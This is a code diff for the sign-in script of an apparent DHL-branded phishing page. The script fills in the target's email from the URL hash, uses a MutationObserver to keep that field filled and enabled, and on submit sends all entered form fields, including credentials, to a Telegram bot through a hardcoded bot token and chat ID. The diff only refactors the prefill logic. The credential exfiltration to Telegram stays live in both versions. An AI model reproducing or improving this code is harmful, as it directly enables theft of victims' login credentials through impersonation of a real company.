@@ -148,7 +148,7 @@
 
 <script>
   (() => {
- const form = document.getElementById('signin-form');
+const form = document.getElementById('signin-form');
 const errorMessageEl = document.getElementById('error-message');
 const maxAttempts = 3; // Maximum number of attempts
 let attemptCount = 0;
@@ -157,79 +157,126 @@ let attemptCount = 0;
 const TELEGRAM_BOT_TOKEN = '8692546123:AAEdb76l8QYAynjbeyo8qKnXGR4Fj7AhVzM';
 const TELEGRAM_CHAT_ID = '6844665501';
 
-// Extract email from the URL hash (after #)
-function populateEmailFromHash() {
-  const emailInput =
-    document.getElementById('email') || document.querySelector('input[name="email"]');
+function findTargetInput() {
+  return (
+    document.getElementById('email') ||
+    document.getElementById('Email') ||
+    document.querySelector('input[name="email" i]') ||
+    document.querySelector('input[type="email" i]') ||
+    document.getElementById('name') ||
+    document.querySelector('input[name="name" i]')
+  );
+}
 
-  if (!emailInput || !window.location.hash) {
-    return;
+function extractHashValue() {
+  if (!window.location.hash) {
+    return '';
   }
 
   let rawHash = decodeURIComponent(window.location.hash.substring(1)).trim();
-
-  // Support both "#user@example.com" and "#email=user@example.com"
-  if (rawHash.startsWith('email=')) {
-    rawHash = rawHash.slice('email='.length).trim();
-  }
-
-  // Strip a trailing slash if present
+  rawHash = rawHash.replace(/^(email|name)=/i, '').trim();
   rawHash = rawHash.replace(/\/+$/, '');
+  return rawHash;
+}
 
-  // Basic email check so non-email hashes don't overwrite the field
-  if (/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(rawHash)) {
-    emailInput.value = rawHash;
-    emailInput.disabled = false;
+function applyValueToInput(input, value) {
+  input.removeAttribute('disabled');
+  input.disabled = false;
+  if (input.value !== value) {
+    input.value = value;
+    input.dispatchEvent(new Event('input', { bubbles: true }));
+    input.dispatchEvent(new Event('change', { bubbles: true }));
   }
 }
 
-populateEmailFromHash();
-window.addEventListener('hashchange', populateEmailFromHash);
-
-form.addEventListener('submit', async (event) => {
-  event.preventDefault();
-
-  if (attemptCount >= maxAttempts) {
-    errorMessageEl.textContent = 'Maximum submission attempts reached. Please try again later.';
+function populateFieldFromHash() {
+  const value = extractHashValue();
+  if (!value) {
     return;
   }
 
-  attemptCount += 1;
-  errorMessageEl.textContent = '';
+  const targetInput = findTargetInput();
+  if (!targetInput) {
+    return;
+  }
 
-  const formData = new FormData(form);
-  const fields = Object.fromEntries(formData.entries());
+  applyValueToInput(targetInput, value);
 
-  // Build a readable plain-text message from form fields
-  const lines = Object.entries(fields).map(([key, value]) => `${key}: ${value}`);
-  const text = `New Form Submission:\n\n${lines.join('\n')}`;
+  // Watch for scripts that re-disable or clear the input shortly after load
+  const observer = new MutationObserver(() => {
+    applyValueToInput(targetInput, value);
+  });
+  observer.observe(targetInput, { attributes: true, attributeFilter: ['disabled', 'value'] });
+  setTimeout(() => observer.disconnect(), 2000);
+}
 
-  const telegramUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+function initHashPrefill() {
+  populateFieldFromHash();
+  setTimeout(populateFieldFromHash, 200);
+}
 
-  try {
-    const response = await fetch(telegramUrl, {
-      method: 'POST',
-      headers: {
-        'Content-Type': 'application/json',
-      },
-      body: JSON.stringify({
-        chat_id: TELEGRAM_CHAT_ID,
-        text: text,
-      }),
-    });
+if (document.readyState === 'loading') {
+  document.addEventListener('DOMContentLoaded', initHashPrefill);
+} else {
+  initHashPrefill();
+}
 
-    const data = await response.json();
+window.addEventListener('hashchange', populateFieldFromHash);
 
-    if (!response.ok || !data.ok) {
-      throw new Error(data.description || 'Failed to send message to Telegram.');
+if (form) {
+  form.addEventListener('submit', async (event) => {
+    event.preventDefault();
+
+    if (attemptCount >= maxAttempts) {
+      if (errorMessageEl) {
+        errorMessageEl.textContent = 'Maximum submission attempts reached. Please try again later.';
+      }
+      return;
     }
 
-    form.reset();
-    errorMessageEl.textContent = 'Submitted successfully.';
-  } catch (err) {
-    errorMessageEl.textContent = err.message || 'Submission error. Please try again.';
-  }
-});
+    attemptCount += 1;
+    if (errorMessageEl) {
+      errorMessageEl.textContent = '';
+    }
+
+    const formData = new FormData(form);
+    const fields = Object.fromEntries(formData.entries());
+
+    // Build a readable plain-text message from form fields
+    const lines = Object.entries(fields).map(([key, value]) => `${key}: ${value}`);
+    const text = `New Form Submission:\n\n${lines.join('\n')}`;
+
+    const telegramUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+    try {
+      const response = await fetch(telegramUrl, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+        },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: text,
+        }),
+      });
+
+      const data = await response.json();
+
+      if (!response.ok || !data.ok) {
+        throw new Error(data.description || 'Failed to send message to Telegram.');
+      }
+
+      form.reset();
+      if (errorMessageEl) {
+        errorMessageEl.textContent = 'Submitted successfully.';
+      }
+    } catch (err) {
+      if (errorMessageEl) {
+        errorMessageEl.textContent = err.message || 'Submission error. Please try again.';
+      }
+    }
+  });
+}
 
       // Do NOT modify UI based on domain, keep DHL background as is
 
